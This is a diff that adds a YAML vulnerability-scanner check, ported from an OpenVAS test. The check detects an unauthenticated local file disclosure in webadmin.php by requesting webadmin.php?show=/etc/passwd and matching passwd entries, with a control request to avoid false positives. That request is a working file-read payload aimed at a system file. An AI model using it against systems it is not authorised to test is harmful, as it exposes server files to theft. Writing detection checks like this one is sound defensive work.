@@ -1,0 +1,102 @@
+# webadmin.php show parameter local file disclosure (no CVE)
+#
+# The unprotected webadmin.php administration script returns the file named in its show parameter, so
+# webadmin.php?show=%2Fetc%2Fpasswd shows /etc/passwd.
+#
+# Detection (QoD 75): the request must return a passwd entry (root:...:0:0 or :0:1), and the same request for a file
+# name that cannot exist must not, so catch-all servers are not reported.
+#
+# Ported from OpenVAS/Greenbone NVT pre2008/unprotected_webadmin_php.nasl (GPL-2.0-only). Improvement over the NVT:
+# nonexistent-file control.
+uid: 927230d9-3a7b-4997-a04c-c5684029cbe1
+name: "webadmin.php show parameter local file disclosure"
+description: |
+  The webadmin.php administration script returns the content of the file named in its show parameter without a
+  login, which lets anyone read local files.
+
+  This check requests webadmin.php?show=/etc/passwd in the web root and the /cgi-bin and /scripts directories, and
+  reports the script when the reply holds a passwd entry. The same request for a file that cannot exist must not
+  return one, so catch-all servers are not reported.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [webadmin, php, lfi, file-disclosure]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-r
+    action: set_var
+    var_name: r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["", "/cgi-bin", "/scripts"]
+
+  - id: probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/webadmin.php?show=%2Fetc%2Fpasswd"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: r
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(r.body) == "string" { r.body } else { "" };
+      #{ ok: r.status == 200 && ereg("root:.*:0:[01]:", b) }
+    store_as: m
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "m.ok"
+    path: "{{dir}}/webadmin.php?show=%2Fetc%2F{{g.ctl}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: m.ok && ctl.status > 0 && !ereg("root:.*:0:[01]:", b) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "webadmin.php show parameter local file disclosure"
+        description: "webadmin.php?show=/etc/passwd returned the content of /etc/passwd without a login, while the same request for a file that does not exist did not."
+        remediation: "Remove webadmin.php from the web server or restrict it to trusted networks behind authentication."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/webadmin.php?show=/etc/passwd returned a local system file"
+      stop: true
